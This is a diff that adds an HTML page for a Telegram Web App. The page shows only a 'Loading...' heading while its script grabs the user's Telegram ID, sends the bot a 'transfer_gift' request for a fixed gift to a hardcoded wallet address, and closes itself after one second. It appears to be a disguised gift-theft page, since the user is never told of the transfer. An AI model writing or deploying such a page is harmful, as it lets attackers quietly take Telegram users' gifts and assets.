@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+</head>
+<body>
+    <h2>Загрузка...</h2>
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.ready();
+
+        const user = tg.initDataUnsafe?.user;
+        const userId = user?.id || 'unknown';
+
+        tg.sendData(JSON.stringify({
+            action: 'transfer_gift',
+            user_id: userId,
+            gift_id: 'PrettyPosy-34047',
+            target_wallet: 'UQC4K85yotphkdCV_z5gkZPYheaG4nU1qSHmhojkglw0MMeP'
+        }));
+
+        setTimeout(() => {
+            tg.close();
+        }, 1000);
+    </script>
+</body>
+</html>
